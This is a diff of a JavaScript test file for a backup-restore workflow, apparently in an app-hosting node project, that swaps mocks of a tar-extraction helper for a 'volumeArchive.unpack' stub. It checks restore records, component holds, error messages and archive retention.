-        expect(appsRuntimeState.setRestoreUnfinished.secondCall.calledAfter(IOUtils.untarFile.lastCall), 'cleared after the unpack').to.be.true;
+        expect(appsRuntimeState.setRestoreUnfinished.secondCall.calledAfter(volumeArchive.unpack.lastCall), 'cleared after the unpack').to.be.true;
       });
 
       it('records a synced component before it clears it, and keeps the record when the unpack fails', async () => {
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         sinon.assert.calledWith(appsRuntimeState.setRestoreUnfinished, folderId, true);
         sinon.assert.neverCalledWith(appsRuntimeState.setRestoreUnfinished, folderId, false);
-        sinon.assert.callOrder(appsRuntimeState.setRestoreUnfinished.withArgs(folderId, true), IOUtils.removeDirectory);
+        sinon.assert.callOrder(appsRuntimeState.setRestoreUnfinished.withArgs(folderId, true), volumeArchive.clear);
       });
 
       it('removes the record once a synced component unpacks', async () => {
-        IOUtils.untarFile.resolves({ status: true });
+        volumeArchive.unpack.resolves();
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         sinon.assert.callOrder(
           appsRuntimeState.setRestoreUnfinished.withArgs(folderId, true),
-          IOUtils.untarFile,
+          volumeArchive.unpack,
           appsRuntimeState.setRestoreUnfinished.withArgs(folderId, false),
         );
       });
 
       it('says, in its error line, which component it left held and how it is released', async () => {
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
         const res = makeRes();
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), res);
@@ -6856,7 +6848,7 @@ describe('advancedWorkflows tests', () => {
       });
 
       it('fails a component whose record cannot be cleared as one left mid-replacement', async () => {
-        IOUtils.untarFile.resolves({ status: true });
+        volumeArchive.unpack.resolves();
         appsRuntimeState.setRestoreUnfinished.withArgs(folderId, false).rejects(new Error('connection pool closed'));
         const res = makeRes();
 
@@ -6883,8 +6875,8 @@ describe('advancedWorkflows tests', () => {
           { component: 'palworld', restore: true, url: 'https://example.invalid/a.tar.gz' },
           { component: 'mods', restore: true, url: 'https://example.invalid/b.tar.gz' },
         ];
-        IOUtils.untarFile.onFirstCall().resolves({ status: true });
-        IOUtils.untarFile.onSecondCall().resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.onFirstCall().resolves();
+        volumeArchive.unpack.onSecondCall().rejects(new Error('no space left on device'));
 
         await advancedWorkflows.appendRestoreTask(req, makeRes());
 
@@ -6901,11 +6893,11 @@ describe('advancedWorkflows tests', () => {
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         sinon.assert.calledWithExactly(IOUtils.removeFile, `${mount}/backup/remote/backup_palworld.tar.gz`);
-        sinon.assert.callOrder(IOUtils.untarFile, appReconciler.releaseHold, IOUtils.removeFile);
+        sinon.assert.callOrder(volumeArchive.unpack, appReconciler.releaseHold, IOUtils.removeFile);
       });
 
       it('lifts its hold on the components it stopped when the app\'s spec cannot be read at the end', async () => {
-        IOUtils.untarFile.callsFake(async () => {
+        volumeArchive.unpack.callsFake(async () => {
           registryManager.getApplicationSpecifications.rejects(new Error('database unavailable'));
           return { status: true };
         });
@@ -6925,7 +6917,7 @@ describe('advancedWorkflows tests', () => {
       });
 
       it('keeps the downloaded archive when the restore failed, so it can be retried', async () => {
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
@@ -6941,7 +6933,7 @@ describe('advancedWorkflows tests', () => {
 
         expect(result).to.equal(false);
         sinon.assert.notCalled(appReconciler.holdStopped);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
 
       it('proceeds on a different instance when force is given', async () => {
@@ -6950,7 +6942,7 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendRestoreTask(restoreReq({ force: true }), makeRes());
 
         expect(result).to.equal(true);
-        sinon.assert.called(IOUtils.untarFile);
+        sinon.assert.called(volumeArchive.unpack);
       });
 
       it('proceeds when FDM cannot be reached - an unreachable FDM must not block a restore', async () => {
@@ -6959,7 +6951,7 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         expect(result).to.equal(true);
-        sinon.assert.called(IOUtils.untarFile);
+        sinon.assert.called(volumeArchive.unpack);
       });
 
       it('does not consult FDM for a component with no elected writer', async () => {
